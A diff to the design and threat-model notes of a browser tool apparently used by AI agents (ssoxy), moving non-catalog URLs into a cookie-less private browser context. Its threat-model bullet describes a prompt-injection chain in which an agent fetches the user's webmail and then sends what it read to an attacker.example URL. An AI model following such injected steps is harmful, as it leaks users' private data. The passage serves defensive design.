@@ -114,9 +114,12 @@ automated; that is the way to Google. ssoxy reaches it two ways, in this order:
 
 **The user's session only for the catalog's sites.** The user's browser, and cookies copied from
 it, serve only the hosts of the sites in the catalog and those the user lists in `webtools.allow`
-in ssoxy's config file. Any other URL, such as a link an agent passes to `fetch`, loads only in
-ssoxy's profile, and `--devtools running` refuses it. Every load goes through one function that
-also refuses anything but http and https.
+in ssoxy's config file. Any other URL, such as a link an agent passes to `fetch`, loads in a
+browser context of its own (`Target.createBrowserContext`, disposed with its tab): no cookies,
+storage or cache from the profile, like a private window. In ssoxy's profile and in the user's
+browser over DevTools alike (there as a hidden background tab), so `fetch` and `search_site` on
+such a host never carry a session; the extension, whose tabs share the user's profile, never gets
+these URLs. Every load goes through one function that also refuses anything but http and https.
 
 `--devtools dedicated` and `--devtools running` keep one browser each.
 
@@ -249,11 +252,12 @@ make it do with the user's browser.
   (prompt injection): fetch the user's webmail, then fetch `https://attacker.example/?d=<what it
   read>`. ssoxy can't refuse the second fetch, which is an ordinary page load, so it limits the
   first: the user's session serves only the catalog's hosts and the user's `webtools.allow`, and
-  those hosts are search, store and cashback pages. Every other URL loads in ssoxy's own profile,
-  which isn't signed in anywhere the user didn't sign it in. What stays: a page on a catalog host
-  that shows account data (a store's order history), and cookies copied for a sign-in wall, which
-  keep the domain they were set for, so ssoxy's profile is signed in on that whole domain. The
-  host's own approval of tool calls is the other check; the hints don't replace it.
+  those hosts are search, store and cashback pages. Every other URL loads in a private browser
+  context with no cookies at all, so cookies copied for a sign-in wall, which keep the domain
+  they were set for, reach only the catalog's own hosts. Checked live: with one profile holding a
+  cookie for a host, a `fetch` sent it when the host was in `webtools.allow` and sent none when it
+  wasn't. What stays: a page on a catalog host that shows account data, such as a store's order
+  history. The host's own approval of tool calls is the other check; the hints don't replace it.
 - **The user's account flagged for automation.** Loads in the user's browser come from their
   account. ssoxy keeps them to what a person would do: one page per site every 1.5 seconds, four
   tabs at a time, read-only (no click, type or submit), the user's browser only for sites that
